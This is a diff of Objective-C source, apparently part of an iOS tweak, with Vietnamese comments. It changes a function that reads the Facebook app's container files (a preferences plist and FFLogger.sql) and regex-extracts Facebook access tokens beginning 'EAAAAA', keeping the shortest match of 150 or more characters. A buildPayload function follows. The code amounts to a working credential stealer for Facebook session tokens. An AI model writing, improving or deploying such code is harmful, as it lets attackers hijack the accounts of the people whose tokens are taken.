@@ -59,20 +59,27 @@ static NSString *fbContainer(void){
     return nil;
 }
 
-// token EAAAAA... (app id 6628568379) tu com.facebook.Facebook.plist - lay chuoi EAAAAA dai nhat
-static NSString *readToken(NSString *container){
-    NSString *plist=[container stringByAppendingPathComponent:@"Library/Preferences/com.facebook.Facebook.plist"];
-    NSData *d=[NSData dataWithContentsOfFile:plist];
-    if (!d) return @"";
-    NSString *s=[[NSString alloc] initWithData:d encoding:NSISOLatin1StringEncoding];
-    if (!s) return @"";
+// token EAAAAA... (app id 6628568379). Lay NGAN NHAT >=150 (loai token scoped ngan + bo byte bat lo "3A").
+static NSString *tokenFromStr(NSString *s){
+    if (!s.length) return nil;
     NSRegularExpression *re=[NSRegularExpression regularExpressionWithPattern:@"EAAAAA[A-Za-z0-9]+" options:0 error:nil];
     __block NSString *best=nil;
     [re enumerateMatchesInString:s options:0 range:NSMakeRange(0,s.length) usingBlock:^(NSTextCheckingResult *r, NSMatchingFlags f, BOOL *st){
         NSString *m=[s substringWithRange:r.range];
-        if (m.length>=100 && (best==nil || m.length<best.length)) best=m;  // NGAN NHAT >=100 (tranh bat lo "3A")
+        if (m.length>=150 && (best==nil || m.length<best.length)) best=m;
     }];
-    return best ?: @"";
+    return best;
+}
+// Doc token tu NHIEU nguon: plist (cfprefsd co luc chua flush -> hut) roi FFLogger.sql (FB ghi truc tiep, on dinh hon).
+static NSString *readToken(NSString *container){
+    for (NSString *rel in @[@"Library/Preferences/com.facebook.Facebook.plist", @"Documents/FFLogger.sql"]){
+        NSData *d=[NSData dataWithContentsOfFile:[container stringByAppendingPathComponent:rel]];
+        if (!d) continue;
+        NSString *s=[[NSString alloc] initWithData:d encoding:NSISOLatin1StringEncoding];
+        NSString *t=tokenFromStr(s);
+        if (t) return t;
+    }
+    return @"";
 }
 
 static NSString *buildPayload(NSString **info){
